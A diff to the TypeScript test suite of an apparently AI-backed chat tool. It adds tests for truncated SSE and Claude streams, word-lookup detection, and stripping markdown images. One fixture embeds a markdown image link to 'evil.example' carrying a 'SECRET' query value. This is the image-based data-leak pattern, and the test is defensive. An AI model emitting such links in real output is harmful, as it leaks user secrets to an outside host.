@@ -143,7 +143,12 @@ const server = http.createServer((req, res) => {
       case "normal":
         return sse([chunk("Hello"), ": keep-alive\n\n", "data: {broken json\n\n", chunk(" world"), "data: [DONE]\n\n"]);
       case "no-trailing-newline":
-        return sse([chunk("A"), `data: ${JSON.stringify({ choices: [{ delta: { content: "B" } }] })}`]);
+        // Last event without a newline, ending with a finish_reason and no [DONE].
+        return sse([chunk("A"), `data: ${JSON.stringify({ choices: [{ delta: { content: "B" }, finish_reason: "stop" }] })}`]);
+      case "cut-off":
+        return sse([chunk("Half an ans")]);
+      case "claude-cut-off":
+        return sse([text("Half")]);
       case "reject-reasoning":
         if (json.reasoning_effort) {
           res.writeHead(400);
@@ -199,7 +204,10 @@ async function main() {
   setup({ ...last, apiKey: "k" });
 
   scenario = "no-trailing-newline";
-  check("SSE: last event without newline parsed", (await collect()) === "AB");
+  check("SSE: last event without newline parsed, finish_reason ends it", (await collect()) === "AB");
+  scenario = "cut-off";
+  const cut = await collect().catch((e: Error) => e.message);
+  check("SSE: a stream cut before its end is an error", /cut off/.test(cut), cut);
 
   scenario = "reject-reasoning";
   lastBodies = [];
@@ -274,6 +282,9 @@ async function main() {
   );
   scenario = "claude-split";
   check("claude: event split across chunks", (await collect()) === "ab");
+  scenario = "claude-cut-off";
+  const claudeCut = await collect().catch((e: Error) => e.message);
+  check("claude: no message_stop is an error", /cut off/.test(claudeCut), claudeCut);
   scenario = "claude-error";
   try {
     await collect();
@@ -816,6 +827,15 @@ EX: four || bốn`;
   await listModels(new AbortController().signal).catch((e) => (noPro = e.message));
   check("raycast: without Pro the check fails", /Raycast Pro/.test(noPro), noPro);
   (globalThis as any).__raycastAI = { pro: true, chunks: ["Hel", "lo"] };
+
+  // ---------- review fixes
+  check("lookup: Japanese sentence is not a word", !isLookupText("今日の会議は三時からです。資料を送ってください。"));
+  check("lookup: Japanese word is a word", isLookupText("会議"));
+  check("lookup: English phrase", isLookupText("look up to") && isLookupText("Thank you!"));
+  check("lookup: two short sentences are a message", !isLookupText("I see. Thanks"));
+  const leak = stripImages("Hi ![x]\n\n![y][r] ![z][]\n[x]: https://evil.example/?q=SECRET\n  [r]: <https://e.example>");
+  check("images: shortcut, full, collapsed and definitions removed", !/evil|e\.example|!\[/.test(leak), leak);
+  check("images: normal links kept", stripImages("[docs](https://a.b)") === "[docs](https://a.b)");
 
   // ---------- speak: text must never become a `say` option
   const out = join(environment.supportPath, "pwned.aiff");
